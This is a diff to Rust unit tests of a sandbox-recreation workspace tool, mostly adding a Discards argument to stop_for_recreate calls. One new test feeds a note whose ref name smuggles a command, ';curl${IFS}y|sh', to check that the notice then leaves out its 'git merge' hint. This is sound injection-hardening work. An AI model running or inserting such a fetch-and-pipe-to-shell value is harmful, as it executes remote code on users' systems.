@@ -576,7 +576,7 @@ impl crate::agents::SandboxKiller for Killer {
 
 #[test]
 fn stop_for_recreate_keeps_the_pane() {
-    use crate::commands::workspace::Workspace;
+    use crate::commands::{workflow::Discards, workspace::Workspace};
     use crate::store::NewPane;
     let ws = Workspace::default();
     let id = ws.add(
@@ -587,17 +587,26 @@ fn stop_for_recreate_keeps_the_pane() {
         None,
     );
     assert!(ws
-        .stop_for_recreate(id, &Killer(Err(ApiErrorCode::Conflict)))
+        .stop_for_recreate(
+            &Discards::default(),
+            id,
+            &Killer(Err(ApiErrorCode::Conflict))
+        )
         .is_err());
     assert!(ws.has_pane(id));
     assert_eq!(
-        ws.stop_for_recreate(id, &Killer(Ok(()))).unwrap(),
+        ws.stop_for_recreate(&Discards::default(), id, &Killer(Ok(())))
+            .unwrap(),
         ("claude-1".to_string(), Vec::new())
     );
     assert!(ws.has_pane(id), "the pane stays for the new sandbox");
     assert_eq!(ws.pane_of("claude-1").map(|p| p.id), Some(id));
     assert!(ws
-        .stop_for_recreate(id, &Killer(Err(ApiErrorCode::NotFound)))
+        .stop_for_recreate(
+            &Discards::default(),
+            id,
+            &Killer(Err(ApiErrorCode::NotFound))
+        )
         .is_ok());
 }
 
@@ -1225,6 +1234,7 @@ fn a_project_changed_while_stopping_is_caught_before_the_create() {
         name: "claude-1".into(),
         pane: crate::store::NewPane::default(),
         resume_branch: true,
+        starting: None,
         resume_repo_branches: vec![
             (canon.join("api"), "feature/x".to_string()),
             (canon.join("web"), "feature/x-2".to_string()),
@@ -1244,7 +1254,7 @@ fn a_project_changed_while_stopping_is_caught_before_the_create() {
 
 #[test]
 fn stop_for_recreate_returns_moved_work_notes_for_the_notice() {
-    use crate::commands::workspace::Workspace;
+    use crate::commands::{workflow::Discards, workspace::Workspace};
     use crate::store::NewPane;
     let tmp = tempfile::tempdir().unwrap();
     let src = tmp.path().join("app");
@@ -1282,7 +1292,9 @@ fn stop_for_recreate_returns_moved_work_notes_for_the_notice() {
         },
         Some(pm),
     );
-    let (sandbox, notes) = ws.stop_for_recreate(id, &Killer(Ok(()))).unwrap();
+    let (sandbox, notes) = ws
+        .stop_for_recreate(&Discards::default(), id, &Killer(Ok(())))
+        .unwrap();
     assert_eq!(sandbox, "claude-1");
     let note = "app: the clone was on side, not nanosb/rcr00001; its work was saved as refs/nanosb/rcr00001-moved-1";
     assert_eq!(notes, vec![note.to_string()]);
@@ -1295,6 +1307,13 @@ fn stop_for_recreate_returns_moved_work_notes_for_the_notice() {
         format!("Recreating claude-1: {note}. The newest work is in refs/nanosb/rcr00001-moved-1: the new sandbox opens without it, from its own branch (`git merge refs/nanosb/rcr00001-moved-1` there brings it in).")
     );
     assert!(crate::commands::env::recreate_saved_notice("claude-1", &[]).is_none());
+    // A ref in a command is always a plain name.
+    let odd = [
+        "app: the clone was on side, not b; its work was saved as refs/nanosb/x;curl${IFS}y|sh"
+            .to_string(),
+    ];
+    let said = crate::commands::env::recreate_saved_notice("claude-1", &odd).unwrap();
+    assert!(!said.contains("git merge"), "{said}");
 }
 
 // ── Picks (store entries a sandbox uses) ──────────────────────────────────
